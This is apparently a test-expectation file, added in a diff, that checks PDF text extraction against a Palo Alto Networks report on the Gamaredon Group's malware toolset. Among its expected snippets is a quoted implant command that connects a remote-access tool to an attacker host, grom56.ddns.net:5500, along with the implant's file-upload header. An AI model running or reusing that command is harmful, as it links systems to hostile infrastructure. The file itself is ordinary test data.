@@ -1,0 +1,82 @@
+# Written from rendered pages of paloalto-gamaredon.pdf; see corpus/expect/README.md.
+
+[[heading]]
+text = "The Gamaredon Group Toolset Evolution"
+level = 1
+
+[[heading]]
+text = "Gamaredon: Historical Tool Analysis"
+level = 2
+
+[[heading]]
+text = "Trends Across Implants"
+level = 2
+
+[[heading]]
+text = "Appendix B: Indicators of Compromise"
+level = 2
+
+[[heading]]
+text = "Downloader: MSO1567.dls / LocalSMS.dll"
+level = 3
+
+[[order]]
+phrases = [
+  "Gamaredon: Historical Tool Analysis",
+  "Custom Implants",
+  "Trends Across Implants",
+  "Final Word",
+  "Appendix A: Custom Implant Analyses",
+  "Appendix B: Indicators of Compromise",
+]
+
+[[code]]
+text = "start winlogons -autoreconnect -id:%sP% -connect grom56.ddns.net:5500"
+
+[[code]]
+text = 'Content-Disposition: form-data; name="file"; filename="<AbsoluteFilePathInTemporaryLocation>"'
+
+[[verbatim]]
+text = "We have labelled this threat group the Gamaredon Group and our research shows that the Gamaredon Group has been active since at least 2013."
+
+[[verbatim]]
+text = 'Ensure “%LOCALAPPDATA%\Microsoft\Windows\” exists'
+
+[[figure]]
+page = 2
+box = [36, 28, 341, 309]
+caption_contains = "Figure 1"
+
+[[figure]]
+page = 6
+box = [36, 28, 524, 389]
+caption_contains = "Figure 5"
+
+[[figure]]
+page = 7
+box = [36, 377, 411, 579]
+caption_contains = "Figure 6"
+
+[[figure]]
+page = 8
+box = [36, 532, 411, 627]
+caption_contains = "Figure 7"
+
+[[table]]
+page = 4
+header = ["SHA256", "Filename", "Compile Time", "PDB Path"]
+
+[[absent]]
+text = "The Gamaredon Group Toolset Evolution - Palo Alto Networks Blog"
+
+[[absent]]
+text = "http://researchcenter.paloaltonetworks.com/2017/02/unit-42-title-gamaredon-group-toolset-evolution/"
+
+[[absent]]
+text = "3/1/2017"
+
+[[not_heading]]
+text = "Figure 6 Overview of the relationships"
+
+[[not_heading]]
+text = "Special thanks go out to Tom Lancaster"
